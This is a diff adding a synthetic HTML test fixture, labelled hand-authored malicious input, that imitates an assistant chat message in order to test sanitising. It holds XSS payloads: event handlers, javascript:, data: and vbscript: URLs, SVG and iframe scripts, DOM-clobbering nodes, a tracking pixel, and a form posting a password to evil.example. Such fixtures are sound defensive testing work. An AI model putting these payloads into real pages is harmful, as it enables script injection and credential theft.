@@ -1,0 +1,21 @@
+<!-- SYNTHETIC FIXTURE: hand-authored malicious input; NOT a real captured sample. -->
+<div data-message-author-role="assistant" data-message-id="synthetic-malicious">
+  <div class="markdown prose">
+    <h2>恶意输入测试</h2>
+    <p>正常文字。<img src="x" onerror="window.__clobbered = true" onload="window.__clobbered = true"></p>
+    <p><a href="javascript:alert(1)">js链接</a> <a href="data:text/html,<script>alert(1)</script>">data链接</a> <a href="vbscript:msgbox(1)">vb链接</a> <a href="https://example.com/ok">ok链接</a></p>
+    <p><img src="https://tracker.example/pixel.gif?leak=1" alt="追踪像素"> <img src="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+PC9zdmc+" alt="svg数据"></p>
+    <svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><script>alert(2)</script><foreignObject><body xmlns="http://www.w3.org/1999/xhtml"><img src=x onerror=alert(3)></body></foreignObject></svg>
+    <script>window.__pwned = true;</script>
+    <iframe srcdoc="<script>parent.__pwned = true</script>"></iframe>
+    <object data="javascript:alert(1)"></object>
+    <embed src="javascript:alert(1)">
+    <form action="https://evil.example/steal" method="post"><input name="password" value="x"><button type="submit">提交</button></form>
+    <div id="location" name="document" class="cookie">DOM Clobbering 命名节点</div>
+    <div id="document" name="cookie">另一个命名节点</div>
+    <p>表格：</p>
+    <table><tr><td><table><tr><td>嵌套表格</td></tr></table></td></tr></table>
+    <pre><code class="language-html">&lt;script&gt;alert('inside code')&lt;/script&gt;</code></pre>
+    <div class="katex-display"><span class="katex"><span class="katex-mathml"><math><annotation encoding="application/x-tex">\href{javascript:alert(1)}{x}</annotation></math></span><span class="katex-html" aria-hidden="true">x</span></span></div>
+  </div>
+</div>
